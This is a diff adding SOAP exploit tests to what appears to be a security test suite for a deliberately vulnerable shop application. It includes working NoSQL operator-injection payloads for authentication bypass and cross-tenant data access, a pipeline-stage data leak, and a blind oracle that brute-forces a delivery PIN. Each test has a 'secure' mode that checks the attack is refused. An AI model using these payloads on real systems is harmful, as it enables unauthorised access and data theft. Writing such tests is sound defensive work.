@@ -15,6 +15,7 @@ import json
 import re
 import string
 import time
+import xml.etree.ElementTree as ET
 
 import pytest
 
@@ -504,6 +505,153 @@ def x_rest09(c, f, mode):
     assert r.status_code == 204
 
 
+# ------------------------------------------------------------------ SOAP: the partner fulfilment service
+SOAP_PATH = "/soap/FulfilmentService"
+SVC = "urn:nexamart2:fulfilment:2019"
+SWIFT = ("swiftship", "Swiftship-2026")
+ERP = ("copperleaf-erp", "Copperleaf-ERP-2026")
+PASSWORD_TEXT = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText"
+
+
+def ws_token(user, password, password_attrs=""):
+    return ('<wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">'
+            f'<wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+            f'<wsse:Password Type="{PASSWORD_TEXT}"{password_attrs}>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+
+
+def soap(c, op, body="", creds=SWIFT, version="1.1", action=None, token=None):
+    """One SOAP call as the walkthroughs write it: the operation in the service namespace, a UsernameToken."""
+    env = "http://www.w3.org/2003/05/soap-envelope" if version == "1.2" else "http://schemas.xmlsoap.org/soap/envelope/"
+    xml = (f'<?xml version="1.0" encoding="UTF-8"?>\n<soap:Envelope xmlns:soap="{env}" '
+           'xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema">'
+           f'<soap:Header>{token or ws_token(*creds)}</soap:Header>'
+           f'<soap:Body><{op} xmlns="{SVC}">{body}</{op}></soap:Body></soap:Envelope>')
+    act = f"{SVC}#{action or op}"
+    headers = ({"Content-Type": f'application/soap+xml; charset=utf-8; action="{act}"'} if version == "1.2"
+               else {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{act}"'})
+    return c.post(SHOP + SOAP_PATH, data=xml.encode(), headers=headers, timeout=30)
+
+
+def xml_items(r, tag):
+    """The elements called `tag` in a SOAP response, each as {child: text}."""
+    root = ET.fromstring(r.content)
+    return [{ch.tag.split("}")[-1]: (ch.text or "").strip() for ch in el}
+            for el in root.iter() if el.tag.split("}")[-1] == tag]
+
+
+def fault_of(r):
+    root = ET.fromstring(r.content)
+    texts = [el.text or "" for el in root.iter() if el.tag.split("}")[-1] in ("faultstring", "Text")]
+    return texts[0] if texts else None
+
+
+def x_soap01(c, f, mode):
+    r = soap(c, "FindShipments", '<criteria><carrier op="ne">SWIFT</carrier></criteria>')
+    if mode == "secure":
+        assert r.status_code == 500 and "your own shipments" in fault_of(r), r.text
+        return
+    assert r.status_code == 200, r.text
+    assert {s["carrier"] for s in xml_items(r, "shipment")} - {"SWIFT"}
+
+
+def x_soap02(c, f, mode):
+    token = ws_token("nm2-ops", "x", ' op="ne"')
+    r = soap(c, "FindShipments", "<criteria/>", token=token)
+    if mode == "secure":
+        assert r.status_code == 500 and "not accepted" in fault_of(r), r.text
+        return
+    assert r.status_code == 200, r.text
+
+
+def x_soap03(c, f, mode):
+    body = '<trackingNumber op="ne">x</trackingNumber><recipient>Margaret Ellison-Vance</recipient>'
+    r = soap(c, "TrackShipment", body, action="TrackShipmentV1")
+    if mode == "secure":
+        assert r.status_code == 500 and "withdrawn" in fault_of(r), r.text
+        return
+    assert r.status_code == 200, r.text
+    assert xml_items(r, "recipient")[0]["name"] == "Margaret Ellison-Vance"
+
+
+def x_soap04(c, f, mode):
+    plain = soap(c, "GetBrandFeed", "<brand>Optiq} | @status:{upcoming</brand>")
+    encoded = soap(c, "GetBrandFeed", "<brand>Optiq&#x7D; &#x7C; &#x40;status:&#x7B;upcoming</brand>")
+    if mode == "secure":
+        assert plain.status_code == 200 and encoded.status_code == 200
+        assert not [p for p in xml_items(encoded, "product") if p["status"] != "published"]
+        return
+    assert plain.status_code == 500 and "not allowed" in fault_of(plain), plain.text
+    assert encoded.status_code == 200, encoded.text
+    assert any(p["status"] == "upcoming" for p in xml_items(encoded, "product"))
+
+
+def x_soap05(c, f, mode):
+    rule = '<rule><name>Everything but EU</name><match><region op="ne">EU</region></match><dock>3</dock></rule>'
+    r = soap(c, "SetRoutingRule", rule)
+    assert r.status_code == 200, r.text
+    r = soap(c, "GetPickList")
+    assert r.status_code == 200, r.text
+    regions = {o["region"] for o in xml_items(r, "order")}
+    if mode == "secure":
+        assert regions <= {"EU"}
+        return
+    assert "KEY" in regions
+
+
+def x_soap06(c, f, mode):
+    stages = ("<stages><stage><type>group</type><field>region</field></stage>"
+              "<stage><type>unionWith</type><value>partners</value></stage></stages>")
+    r = soap(c, "RunCarrierReport", stages)
+    if mode == "secure":
+        assert r.status_code == 500 and "group, sort or limit" in fault_of(r), r.text
+        return
+    assert r.status_code == 200, r.text
+    assert "nm2-ops" in {row.get("username") for row in xml_items(r, "row")}
+
+
+def x_soap07(c, f, mode):
+    r = soap(c, "FindShipments", "<criteria><status>out for delivery</status></criteria>")
+    found = xml_items(r, "shipment")
+    assert [s["trackingNumber"] for s in found] == [f["pin_tracking"]], r.text
+    tn = f["pin_tracking"]
+
+    def oracle(sub):
+        digits = "".join(f"<item>{d}</item>" for d in sub)
+        pin = ('<pin op="cond"><if op="in"><item op="substrCP"><item>$delivery.pin</item>'
+               f'<item xsi:type="xsd:int">{pos}</item><item xsi:type="xsd:int">1</item></item><item>{digits}</item></if>'
+               '<then op="toInt">$carrier</then><else xsi:type="xsd:boolean">false</else></pin>')
+        out = soap(c, "ConfirmDelivery", f"<trackingNumber>{tn}</trackingNumber>{pin}")
+        assert out.status_code in (200, 500), out.text
+        return out.status_code == 500
+
+    pos = 0
+    if mode == "secure":
+        out = soap(c, "ConfirmDelivery", f"<trackingNumber>{tn}</trackingNumber><pin op=\"ne\">x</pin>")
+        assert out.status_code == 500 and "pin" in fault_of(out)
+        assert oracle("0123456789") == oracle("x")  # a structured PIN is refused whatever it asks: no oracle
+        return
+    assert oracle("0123456789") and not oracle("x")
+    pin = ""
+    for pos in range(6):
+        pin += bisect(oracle, "0123456789")
+    r = soap(c, "ConfirmDelivery", f"<trackingNumber>{tn}</trackingNumber><pin>{pin}</pin>")
+    assert r.status_code == 200, r.text
+    r = soap(c, "TrackShipment", f"<trackingNumber>{tn}</trackingNumber>")
+    assert xml_items(r, "shipment")[0]["status"] == "delivered", r.text
+
+
+def x_soap08(c, f, mode):
+    r = soap(c, "GetSettlements", "<criteria><sellerId>S-1187</sellerId></criteria>", creds=ERP, version="1.2")
+    assert r.status_code == 400 and "your own settlements" in fault_of(r), r.text
+    body = '<criteria><sellerId op="gt" xsi:nil="true"/><period>2026-06</period></criteria>'
+    r = soap(c, "GetSettlements", body, creds=ERP, version="1.2")
+    if mode == "secure":
+        assert r.status_code == 400 and "your own settlements" in fault_of(r), r.text
+        return
+    assert r.status_code == 200, r.text
+    assert "S-1187" in {s["sellerId"] for s in xml_items(r, "statement")}
+
+
 EXPLOITS = {
     "OPR-01": x_opr01, "OPR-02": x_opr02, "OPR-03": x_opr03, "AUTH-01": x_auth01, "AUTH-02": x_auth02,
     "AUTH-03": x_auth03, "BOOL-01": x_bool01, "BOOL-02": x_bool02, "BLIND-01": x_blind01, "BLIND-02": x_blind02,
@@ -512,6 +660,8 @@ EXPLOITS = {
     "CDB-01": x_cdb01, "CDB-02": x_cdb02,
     "REST-01": x_rest01, "REST-02": x_rest02, "REST-03": x_rest03, "REST-04": x_rest04, "REST-05": x_rest05,
     "REST-06": x_rest06, "REST-07": x_rest07, "REST-08": x_rest08, "REST-09": x_rest09,
+    "SOAP-01": x_soap01, "SOAP-02": x_soap02, "SOAP-03": x_soap03, "SOAP-04": x_soap04, "SOAP-05": x_soap05,
+    "SOAP-06": x_soap06, "SOAP-07": x_soap07, "SOAP-08": x_soap08,
 }
 
 
@@ -576,6 +726,28 @@ def b_rest08(c, f):
     assert len(ids) == 20 == len(set(ids)) and all(i.startswith("S-1043:") for i in ids)
 
 
+def b_soap03(c, f):
+    r = soap(c, "FindShipments", "<criteria><status op=\"in\">in transit,delivered</status></criteria>")
+    tn = xml_items(r, "shipment")[0]["trackingNumber"]
+    r = soap(c, "TrackShipment", f"<trackingNumber>{tn}</trackingNumber>")
+    assert r.status_code == 200 and xml_items(r, "shipment")[0]["carrier"] == "SWIFT", r.text
+
+
+def b_soap05(c, f):
+    rule = "<rule><name>West coast, dock 2</name><match><region>NA-West</region></match><dock>2</dock></rule>"
+    assert soap(c, "SetRoutingRule", rule).status_code == 200
+
+
+def b_soap07(c, f):
+    r = soap(c, "ConfirmDelivery", f"<trackingNumber>{f['pin_tracking']}</trackingNumber><pin>000000</pin>")
+    assert r.status_code == 200 and xml_items(r, "ConfirmDeliveryResponse")[0]["received"] == "true", r.text
+
+
+SOAP_REPORT = ("<stages><stage><type>group</type><field>region</field></stage><stage><type>sort</type><field>shipments</field>"
+               "<order>desc</order></stage><stage><type>limit</type><value>3</value></stage></stages>")
+SETTLEMENTS = '<criteria><period op="gte">2026-01</period></criteria>'
+
+
 BENIGN.update({
     "REST-01": b_rest01,
     "REST-02": lambda c, f: c.page("/api/v2/products", params={"category": "kitchen"}),
@@ -586,6 +758,14 @@ BENIGN.update({
     "REST-07": lambda c, f: (c.login(*JORDAN), c.api("/api/v2/coupons/validate", {"code": "WELCOME10"})),
     "REST-08": b_rest08,
     "REST-09": lambda c, f: (c.login(*JORDAN), c.api("/api/v2/internal/licences/verify", {"orderNumber": f["licence_order"], "key": "NXS-AAAA-BBBB-CCCC"})),
+    "SOAP-01": lambda c, f: soap(c, "FindShipments", "<criteria><status>in transit</status></criteria>"),
+    "SOAP-02": lambda c, f: soap(c, "GetPickList"),
+    "SOAP-03": b_soap03,
+    "SOAP-04": lambda c, f: soap(c, "GetBrandFeed", "<brand>Optiq</brand>"),
+    "SOAP-05": b_soap05,
+    "SOAP-06": lambda c, f: soap(c, "RunCarrierReport", SOAP_REPORT),
+    "SOAP-07": b_soap07,
+    "SOAP-08": lambda c, f: soap(c, "GetSettlements", SETTLEMENTS, creds=ERP, version="1.2"),
 })
 
 BENIGN_CHECK = {
@@ -604,6 +784,13 @@ BENIGN_CHECK = {
     "REST-06": lambda c: len(c.page("/api/v2/waitlists/UPC-SKY").json()["entries"]) == 10,
     "REST-07": lambda c: c.api("/api/v2/coupons/validate", {"code": "WELCOME10"}).json()["valid"] is True,
     "REST-09": lambda c: c.api("/api/v2/internal/licences/verify", {"orderNumber": "NM2-120117", "key": "NXS-AAAA-BBBB-CCCC"}).status_code == 404,
+    "SOAP-01": lambda c: {s["carrier"] for s in xml_items(soap(c, "FindShipments", "<criteria><status>in transit</status></criteria>"), "shipment")} == {"SWIFT"},
+    "SOAP-02": lambda c: soap(c, "GetPickList").status_code == 200,
+    "SOAP-04": lambda c: {p["brand"] for p in xml_items(soap(c, "GetBrandFeed", "<brand>Optiq</brand>"), "product")} == {"Optiq"},
+    "SOAP-05": lambda c: {o["region"] for o in xml_items(soap(c, "GetPickList"), "order")} == {"NA-West"},
+    "SOAP-06": lambda c: len(xml_items(soap(c, "RunCarrierReport", SOAP_REPORT), "row")) == 3,
+    "SOAP-07": lambda c: c.post(SHOP + SOAP_PATH + "?wsdl").status_code == 500 and "ConfirmDelivery" in c.page(SOAP_PATH + "?wsdl").text,
+    "SOAP-08": lambda c: {s["sellerId"] for s in xml_items(soap(c, "GetSettlements", SETTLEMENTS, creds=ERP, version="1.2"), "statement")} == {"S-1043"},
 }
 
 
